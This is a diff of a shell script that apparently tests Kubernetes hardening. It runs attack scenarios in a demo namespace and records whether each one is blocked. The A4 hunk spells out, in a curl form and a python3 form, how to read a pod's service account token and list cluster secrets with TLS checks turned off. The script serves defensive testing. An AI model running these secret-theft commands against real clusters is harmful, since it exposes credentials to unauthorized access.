@@ -29,14 +29,13 @@ else
   record "A1 Privileged pod + host mount" "Blocked" "-" "See log"
 fi
 
-# ---------- A2: unsigned image with known vulnerabilities ----------
-log "A2 Unsigned vulnerable image running"
-IMG="$(kubectl -n demo get pod "$APP_POD" -o jsonpath='{.spec.containers[0].image}')"
-echo "Running image: $IMG" | tee -a "$LOG"
-if [ -n "$IMG" ]; then
-  record "A2 Unsigned vulnerable image" "Admitted ($IMG)" "No" "No signature or scan check at deployment"
+# ---------- A2: deploy an unsigned image with known vulnerabilities ----------
+log "A2 Deploy unsigned vulnerable image"
+if kubectl apply -f attacks/a2-unsigned-pod.yaml >>"$LOG" 2>&1 \
+   && kubectl -n demo wait --for=condition=Ready pod/a2-unsigned --timeout=90s >>"$LOG" 2>&1; then
+  record "A2 Unsigned vulnerable image" "Succeeded (demo-app:baseline admitted and running)" "No" "No signature or scan check at deployment"
 else
-  record "A2 Unsigned vulnerable image" "Blocked" "-" "See log"
+  record "A2 Unsigned vulnerable image" "Blocked" "-" "Rejected at admission - see log"
 fi
 
 # ---------- A3: shell inside a running container ----------
@@ -48,16 +47,27 @@ else
 fi
 
 # ---------- A4: read secrets with service account token ----------
+# Uses python3 (present in both the baseline and the hardened image; curl is not).
 log "A4 Read secrets with service account token"
-A4_OUT="$(kubectl -n demo exec "$APP_POD" -- sh -c '
-TOKEN=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token 2>/dev/null)
-curl -sk -H "Authorization: Bearer $TOKEN" \
-  https://kubernetes.default.svc/api/v1/namespaces/demo/secrets' 2>&1)"
+A4_OUT="$(kubectl -n demo exec "$APP_POD" -- python3 -c '
+import os, ssl, urllib.request
+p = "/var/run/secrets/kubernetes.io/serviceaccount/token"
+if not os.path.exists(p):
+    print("NO_TOKEN_MOUNTED"); raise SystemExit
+req = urllib.request.Request("https://kubernetes.default.svc/api/v1/namespaces/demo/secrets",
+                             headers={"Authorization": "Bearer " + open(p).read()})
+try:
+    print(urllib.request.urlopen(req, context=ssl._create_unverified_context(), timeout=5).read().decode())
+except Exception as e:
+    print("REQUEST_FAILED", e)
+' 2>&1)"
 echo "$A4_OUT" | head -40 >>"$LOG"
 if echo "$A4_OUT" | grep -q '"db-credentials"'; then
   record "A4 Secret theft via SA token" "Succeeded (secrets listed)" "No" "Service account is over-privileged"
+elif echo "$A4_OUT" | grep -q NO_TOKEN_MOUNTED; then
+  record "A4 Secret theft via SA token" "Blocked" "-" "No service account token mounted"
 else
-  record "A4 Secret theft via SA token" "Blocked" "-" "See log"
+  record "A4 Secret theft via SA token" "Blocked" "-" "API request refused or unreachable - see log"
 fi
 
 # ---------- A5: access a service in another namespace ----------
